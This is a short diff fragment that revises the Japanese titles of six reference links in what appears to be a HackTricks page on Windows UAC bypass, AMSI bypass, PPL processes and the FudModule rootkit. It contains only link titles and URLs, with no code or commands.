-- [1] [最初のエントリ: Welcome と fileless UAC bypass（fodhelper.exe / ms-settings DelegateExecute）](https://winscripting.blog/2017/05/12/first-entry-welcome-and-uac-bypass/)
-- [2] [Memory Patching AMSI Bypass](https://rastamouse.me/memory-patching-amsi-bypass/)
-- [3] [CreateProcessAsPPL – 最小限の PPL process launcher](https://github.com/2x7EQ13/CreateProcessAsPPL)
-- [4] [UpdateProcThreadAttribute function（Win32 apps） - Microsoft Learn](https://learn.microsoft.com/en-us/windows/win32/api/processthreadsapi/nf-processthreadsapi-updateprocthreadattribute)
-- [5] [新たな Exploit Chain が Windows UAC Bypass を可能に](https://www.darkreading.com/vulnerabilities-threats/exploit-chain-windows-uac-bypass)
-- [6] [Lazarus と FudModule Rootkit: Admin-to-Kernel Zero-Day による BYOVD の先へ](https://www.gendigital.com/blog/insights/research/lazarus-and-the-fudmodule-rootkit-beyond-byovd-with-an-admin-to-kernel-zero-day)
+- [1] [最初の投稿: ようこそ、そしてファイルレス UAC バイパス (fodhelper.exe / ms-settings DelegateExecute)](https://winscripting.blog/2017/05/12/first-entry-welcome-and-uac-bypass/)
+- [2] [メモリパッチによる AMSI バイパス](https://rastamouse.me/memory-patching-amsi-bypass/)
+- [3] [CreateProcessAsPPL – 最小構成の PPL プロセスランチャー](https://github.com/2x7EQ13/CreateProcessAsPPL)
+- [4] [UpdateProcThreadAttribute 関数 (Win32 アプリ) - Microsoft Learn](https://learn.microsoft.com/en-us/windows/win32/api/processthreadsapi/nf-processthreadsapi-updateprocthreadattribute)
+- [5] [新たなエクスプロイトチェーンによって可能になった Windows UAC バイパス](https://www.darkreading.com/vulnerabilities-threats/exploit-chain-windows-uac-bypass)
+- [6] [Lazarus と FudModule ルートキット: 管理者権限からカーネル権限へのゼロデイ攻撃による BYOVD の先へ](https://www.gendigital.com/blog/insights/research/lazarus-and-the-fudmodule-rootkit-beyond-byovd-with-an-admin-to-kernel-zero-day)
 
 {{#include ../../banners/hacktricks-training.md}}
